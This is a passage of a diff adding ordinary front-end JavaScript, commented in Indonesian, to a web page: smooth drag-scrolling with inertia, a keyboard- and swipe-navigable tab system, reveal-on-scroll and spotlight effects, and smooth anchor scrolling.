+})();
+
+/* ============================================================
+   5. DRAG-SCROLL SMOOTH (mouse + touch) untuk semua .drag-x
+   + fade tepi kiri/kanan + inersia
+   ============================================================ */
+(function(){
+  const reduce = window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+
+  function initDrag(el){
+    let isDown = false, startX = 0, startScroll = 0, moved = 0;
+    let raf = null, velocity = 0, lastX = 0, lastT = 0, momentum = null;
+
+    function stopMomentum(){
+      if(momentum){ cancelAnimationFrame(momentum); momentum = null; }
+    }
+
+    function updateEdges(){
+      const shell = el.closest('.scroll-shell');
+      if(!shell) return;
+      const max = el.scrollWidth - el.clientWidth;
+      shell.classList.toggle('can-left', el.scrollLeft > 4);
+      shell.classList.toggle('can-right', el.scrollLeft < max - 4);
+    }
+
+    function down(e){
+      if(e.button !== undefined && e.button !== 0) return;
+      // jangan mulai drag kalau klik tombol copy/link
+      if(e.target.closest('button, a, input, textarea, select')) return;
+      stopMomentum();
+      isDown = true;
+      moved = 0;
+      startX = e.clientX;
+      startScroll = el.scrollLeft;
+      lastX = e.clientX;
+      lastT = performance.now();
+      velocity = 0;
+      el.classList.add('dragging');
+      el.setPointerCapture && el.setPointerCapture(e.pointerId);
+    }
+
+    function move(e){
+      if(!isDown) return;
+      const dx = e.clientX - startX;
+      moved = Math.max(moved, Math.abs(dx));
+      el.scrollLeft = startScroll - dx;
+
+      const now = performance.now();
+      const dt = now - lastT;
+      if(dt > 0){
+        velocity = (e.clientX - lastX) / dt;
+        lastX = e.clientX;
+        lastT = now;
+      }
+      e.preventDefault();
+    }
+
+    function up(e){
+      if(!isDown) return;
+      isDown = false;
+      el.classList.remove('dragging');
+      try{ el.releasePointerCapture && el.releasePointerCapture(e.pointerId); }catch(_){}
+
+      // inersia setelah release (hanya kalau memang menggeser)
+      if(!reduce && moved > 6 && Math.abs(velocity) > 0.08){
+        let v = -velocity * 18; // px per frame awal
+        const decay = 0.94;
+        const max = el.scrollWidth - el.clientWidth;
+        (function glide(){
+          if(Math.abs(v) < 0.4) return;
+          el.scrollLeft = Math.max(0, Math.min(max, el.scrollLeft + v));
+          v *= decay;
+          momentum = requestAnimationFrame(glide);
+        })();
+      }
+    }
+
+    el.addEventListener('pointerdown', down);
+    el.addEventListener('pointermove', move, {passive:false});
+    el.addEventListener('pointerup', up);
+    el.addEventListener('pointercancel', up);
+    el.addEventListener('pointerleave', e=>{ if(isDown) up(e); });
+    el.addEventListener('scroll', updateEdges, {passive:true});
+    window.addEventListener('resize', updateEdges);
+
+    // cegah drag gambar bawaan
+    el.addEventListener('dragstart', e=> e.preventDefault());
+
+    updateEdges();
+  }
+
+  document.querySelectorAll('.drag-x').forEach(initDrag);
+
+  // swipe dengan wheel horizontal (shift+wheel sudah native), plus pan via trackpad
+  document.querySelectorAll('.drag-x').forEach(el=>{
+    el.addEventListener('wheel', e=>{
+      if(Math.abs(e.deltaX) > Math.abs(e.deltaY) && e.deltaX !== 0){
+        e.preventDefault();
+        el.scrollLeft += e.deltaX;
+      }
+    }, {passive:false});
+  });
+})();
+
+/* ============================================================
+   6. TAB SYSTEM — klik, keyboard, swipe panel kiri/kanan
+   ============================================================ */
+(function(){
+  const tabsWrap = document.getElementById('mainTabs');
+  if(!tabsWrap) return;
+  const bar = tabsWrap.querySelector('.tab-bar');
+  const panelsWrap = tabsWrap.querySelector('.tab-panels');
+  const buttons = Array.from(tabsWrap.querySelectorAll('.tab-btn'));
+  const panels = Array.from(tabsWrap.querySelectorAll('.tab-panel'));
+  let current = 0;
+
+  function activate(idx, dir){
+    idx = Math.max(0, Math.min(panels.length - 1, idx));
+    if(idx === current && panels[idx].classList.contains('active')) return;
+
+    const dirSign = dir !== undefined ? dir : (idx > current ? 1 : -1);
+    panels.forEach((p,i)=>{
+      p.classList.remove('active');
+      p.style.setProperty('--dir', (i > idx ? 18 : -18) * dirSign + 'px');
+    });
+    buttons.forEach((b,i)=>{
+      b.setAttribute('aria-selected', i === idx ? 'true' : 'false');
+      b.tabIndex = i === idx ? 0 : -1;
+    });
+    panels[idx].classList.add('active');
+    current = idx;
+
+    // scroll tab aktif ke tampilan
+    const btn = buttons[idx];
+    const bRect = btn.getBoundingClientRect();
+    const barRect = bar.getBoundingClientRect();
+    if(bRect.left < barRect.left + 8 || bRect.right > barRect.right - 8){
+      btn.scrollIntoView({behavior:'smooth', inline:'center', block:'nearest'});
+    }
+    // reset scroll panel ke atas saat ganti tab
+    if(panelsWrap) panelsWrap.scrollTop = 0;
+  }
+
+  buttons.forEach((btn, i)=>{
+    btn.addEventListener('click', ()=> activate(i));
+    btn.addEventListener('keydown', e=>{
+      if(e.key === 'ArrowRight'){ e.preventDefault(); activate(i+1, 1); buttons[i+1]?.focus(); }
+      else if(e.key === 'ArrowLeft'){ e.preventDefault(); activate(i-1, -1); buttons[i-1]?.focus(); }
+      else if(e.key === 'Home'){ e.preventDefault(); activate(0, -1); buttons[0].focus(); }
+      else if(e.key === 'End'){ e.preventDefault(); activate(panels.length-1, 1); buttons[panels.length-1].focus(); }
+    });
+  });
+
+  // link nav ke panel tab
+  document.querySelectorAll('a[href^="#panel-"]').forEach(a=>{
+    a.addEventListener('click', e=>{
+      const id = a.getAttribute('href').slice(1);
+      const idx = panels.findIndex(p=>p.id === id);
+      if(idx >= 0){ activate(idx); }
+    });
+  });
+
+  // ===== SWIPE PANEL KIRI/KANAN (touch + pointer) =====
+  let sx = 0, sy = 0, tracking = false, locked = null;
+  const THRESH = 64;
+
+  function isInteractive(t){
+    return !!t.closest('a, button, input, textarea, select, summary, .drag-x, pre, .table-scroll, details, [role="button"]');
+  }
+
+  panelsWrap.addEventListener('pointerdown', e=>{
+    if(e.pointerType === 'mouse' && e.button !== 0) return;
+    if(isInteractive(e.target)) return;
+    if(e.target.closest('.code-group') || e.target.closest('.table-scroll')) return;
+    tracking = true; locked = null;
+    sx = e.clientX; sy = e.clientY;
+  }, {passive:true});
+
+  panelsWrap.addEventListener('pointermove', e=>{
+    if(!tracking) return;
+    const dx = e.clientX - sx;
+    const dy = e.clientY - sy;
+    if(locked === null){
+      if(Math.abs(dx) > 12 && Math.abs(dx) > Math.abs(dy) * 1.4) locked = 'x';
+      else if(Math.abs(dy) > 12) locked = 'y';
+    }
+    if(locked === 'x') e.preventDefault();
+  }, {passive:false});
+
+  function endSwipe(e){
+    if(!tracking) return;
+    tracking = false;
+    if(locked !== 'x'){ locked = null; return; }
+    const dx = e.clientX - sx;
+    if(Math.abs(dx) >= THRESH){
+      if(dx < 0) activate(current + 1, 1);
+      else activate(current - 1, -1);
+    }
+    locked = null;
+  }
+  panelsWrap.addEventListener('pointerup', endSwipe);
+  panelsWrap.addEventListener('pointercancel', ()=>{ tracking = false; locked = null; });
+
+  // inisialisasi
+  buttons[0].tabIndex = 0;
+  buttons.slice(1).forEach(b=>b.tabIndex = -1);
+})();
+
+/* ============================================================
+   7. REVEAL ON SCROLL + SPOTLIGHT
+   ============================================================ */
+(function(){
+  const io = new IntersectionObserver((entries)=>{
+    entries.forEach(en=>{
+      if(en.isIntersecting){
+        en.target.classList.add('in');
+        io.unobserve(en.target);
+      }
+    });
+  }, {threshold:0.08, rootMargin:'0px 0px -40px 0px'});
+  document.querySelectorAll('.reveal').forEach((el,i)=>{
+    el.style.setProperty('--i', i % 8);
+    io.observe(el);
+  });
+
+  document.querySelectorAll('.spotlight').forEach(card=>{
+    card.addEventListener('pointermove', e=>{
+      const r = card.getBoundingClientRect();
+      card.style.setProperty('--mx', ((e.clientX - r.left) / r.width * 100) + '%');
+      card.style.setProperty('--my', ((e.clientY - r.top) / r.height * 100) + '%');
+    });
+  });
+})();
+
+/* ============================================================
+   8. SMOOTH ANCHOR + ACTIVE NAV
+   ============================================================ */
+(function(){
+  document.querySelectorAll('a[href^="#"]').forEach(a=>{
+    a.addEventListener('click', e=>{
+      const id = a.getAttribute('href');
+      if(id === '#' || id.length < 2) return;
+      const target = document.querySelector(id);
+      if(!target) return;
+      e.preventDefault();
+      target.scrollIntoView({behavior:'smooth', block:'start'});
+      history.replaceState(null, '', id);
+    });
+  });
+})();
+</script>
+</body>
+</html>
